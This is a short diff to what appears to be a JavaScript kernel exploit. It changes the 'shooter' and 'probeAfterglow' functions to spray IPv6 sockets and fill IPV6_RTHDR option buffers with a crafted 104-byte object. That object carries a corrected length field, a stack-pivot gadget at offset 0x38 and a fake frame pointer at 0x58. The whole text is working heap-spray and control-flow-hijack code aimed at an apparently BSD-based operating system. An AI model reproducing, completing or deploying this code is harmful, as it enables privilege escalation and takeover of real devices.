@@ -420,6 +420,8 @@ function shooter(gad) {
 
     const body = alloc(TUNE.object);
     wipe(body, TUNE.object);
+    /* 104 bytes is 13 x 8, so ip6r_len must be 12 for IPV6_RTHDR. */
+    body.u8[1] = 12;
     pokeAt(body, 0x38, this.g.pivot);
     pokeAt(body, 0x58, frame.at);
 
@@ -441,7 +443,7 @@ function shooter(gad) {
 
     const socks = [];
     for (let i = 0; i < TUNE.sprays; i++) {
-      const fd = sc(S.socket, 2, 2, 0).i32;
+      const fd = sc(S.socket, 28, 2, 0).i32;
       if (fd < 0) break;
       socks.push(fd);
     }
@@ -454,7 +456,7 @@ function shooter(gad) {
       for (let n = TUNE.sprays; n >= 8; n = Math.floor(n * 3 / 4)) {
         try {
           const probeCalls = [];
-          for (let i = 0; i < n; i++) probeCalls.push([stub, [0, 17, 128, req.at, 40]]);
+          for (let i = 0; i < n; i++) probeCalls.push([stub, [0, 41, 51, body.at, TUNE.object]]);
           hh.prepareMany(probeCalls);
           STATE.batch = n; break;
         } catch (e) { }
@@ -926,7 +928,7 @@ export function probeAfterglow(ctx) {
 
   const socks = [];
   for (let i = 0; i < TUNE.sprays; i++) {
-    const fd = sc(S.socket, 2, 2, 0).i32;
+    const fd = sc(S.socket, 28, 2, 0).i32;
     if (fd < 0) break;
     socks.push(fd);
   }
@@ -934,6 +936,7 @@ export function probeAfterglow(ctx) {
 
   if (socks.length) {
     const body = alloc(TUNE.object); body.u8.fill(0);
+    body.u8[1] = 12;
     const req = alloc(40);
     req.dv.setUint32(0, 1, true);
     pokeAt(req, 8, alloc(16).at);
